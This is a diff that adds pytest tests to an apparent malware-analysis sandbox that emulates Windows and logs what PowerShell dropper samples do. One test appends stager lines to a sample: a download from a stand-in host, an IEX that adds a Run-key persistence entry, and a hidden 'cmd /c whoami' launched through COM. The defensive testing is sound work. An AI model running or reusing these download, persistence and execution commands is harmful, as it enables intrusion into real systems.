@@ -167,3 +167,49 @@ def test_node_ffi_adapter(tmp_path) -> None:
     data = (out / "files" / dump["arc"].split("/", 1)[1]).read_bytes()
     assert data[:2] == b"MZ" and b"Factura 2026-0187 inert stub" in data
     assert any(e["api"] == "node.output" and "Factura 2026-0187 done" in e["args"][0] for e in win.events)
+
+
+def test_powershell_recorders(tmp_path, monkeypatch) -> None:
+    """A stager without P/Invoke: downloads, Start-Process, file writes, Run key, sleep, IEX layers and COM are
+    logged by the recorders (own replacement for box-ps); written bytes are kept as dumps."""
+    pwsh = _pwsh()
+    if not pwsh:
+        pytest.skip("pwsh not available")
+    from docutracex.dynamic import winmock
+    monkeypatch.setenv("WINMOCK_PWSH", pwsh)
+    src = tmp_path / "dropper.ps1"
+    src.write_bytes(_sample("powershell/sample_ps_dynamic_dropper.ps1") + (
+        b"\r\n$wc = New-Object Net.WebClient; $null = $wc.DownloadString('https://cdn-update.example.net/s2.ps1')\r\n"
+        b"IEX \"Set-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' -Name Fx -Value x.exe\"\r\n"
+        b"Start-Sleep -Seconds 600\r\n(New-Object -ComObject WScript.Shell).Run('cmd /c whoami', 0)\r\n"))
+    out = tmp_path / "out"
+    out.mkdir()
+    win = winmock.Win(str(out))
+    winmock.run_ps(win, str(src))
+    win.save()
+    ev = {e["api"]: e for e in win.events}
+    assert ev["powershell.Invoke-WebRequest"]["args"][0] == "https://factura-sync.example.net/pago.php"
+    assert ev["powershell.Start-Process"]["args"][1] == "FACTURA20260187"
+    assert ev["powershell.WebClient.DownloadString"]["args"][0] == "https://cdn-update.example.net/s2.ps1"
+    assert ev["powershell.Set-ItemProperty"]["cat"] == "registry" and "powershell.Invoke-Expression" in ev
+    assert ev["powershell.Start-Sleep"]["args"][0] == "600" and ev["powershell.WScript.Shell.Run"]["cat"] == "process"
+    dump = next(f for f in win.files if "WriteAllBytes" in f["origin"])
+    assert (out / "files" / dump["arc"].split("/", 1)[1]).read_bytes()[:2] == b"MZ"
+
+
+def test_box_ps_comparison() -> None:
+    import ast
+    import re
+    from pathlib import Path
+    # inside.py runs inside the sandbox (not importable here): take the function alone
+    src = Path(__file__).resolve().parents[1] / "docutracex" / "dynamic" / "inside.py"
+    fn = next(n for n in ast.parse(src.read_text()).body if isinstance(n, ast.FunctionDef) and n.name == "_ps_compare")
+    ns: dict = {"_re": re}
+    exec(compile(ast.Module([fn], []), str(src), "exec"), ns)  # noqa: S102
+    report = {"Actions": [{"BehaviorProps": {"uri": "https://factura-sync.example.net/pago.php"}},
+                          {"BehaviorProps": {"processes": ["C:\\Temp\\upd.exe"]}}]}
+    events = [{"api": "powershell.Invoke-WebRequest", "args": ["https://factura-sync.example.net/pago.php"]},
+              {"api": "powershell.IO.File.WriteAllBytes", "args": ["C:\\Temp\\upd.exe", "133 bytes"]}]
+    c = ns["_ps_compare"](report, events)
+    assert c["both"] == ["https://factura-sync.example.net/pago.php"]
+    assert c["only_boxps"] == [] or c["only_boxps"] == ["c:\\temp\\upd.exe"]
